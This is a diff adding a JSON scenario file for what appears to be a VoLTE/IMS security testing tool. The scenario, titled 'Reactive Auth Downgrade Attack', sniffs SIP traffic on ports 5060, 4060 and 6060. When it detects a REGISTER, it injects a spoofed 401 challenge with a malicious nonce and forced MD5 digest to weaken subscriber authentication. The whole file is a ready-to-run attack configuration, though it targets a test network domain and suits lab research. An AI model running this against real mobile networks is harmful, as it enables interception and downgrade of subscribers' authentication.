@@ -1,0 +1,47 @@
+{
+  "mode": "stateful",
+  "metadata": {
+    "name": "Reactive Auth Downgrade Attack",
+    "version": "2.0",
+    "description": "REGISTER 감지 시 악성 nonce로 401 응답하여 인증 다운그레이드 시도 (통합 stateful 모드)"
+  },
+  "context": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org"
+  },
+  "sniffer": {
+    "enabled": true,
+    "interface": "br-volte",
+    "ports": [5060, 4060, 6060]
+  },
+  "triggers": [
+    {
+      "name": "auth_downgrade",
+      "source": "sniff",
+      "on": {
+        "method": "REGISTER"
+      },
+      "actions": [
+        {
+          "type": "respond",
+          "response_code": 100,
+          "reason": "Trying",
+          "delay_ms": 0
+        },
+        {
+          "type": "respond",
+          "response_code": 401,
+          "reason": "Unauthorized",
+          "delay_ms": 50,
+          "headers": {
+            "WWW-Authenticate": "Digest realm=\"ims.mnc001.mcc001.3gppnetwork.org\", nonce=\"MALICIOUS_NONCE_12345\", algorithm=MD5, qop=\"auth\""
+          }
+        }
+      ]
+    }
+  ],
+  "execution": {
+    "type": "reactive",
+    "timeout": 60,
+    "max_triggers": 3
+  }
+}
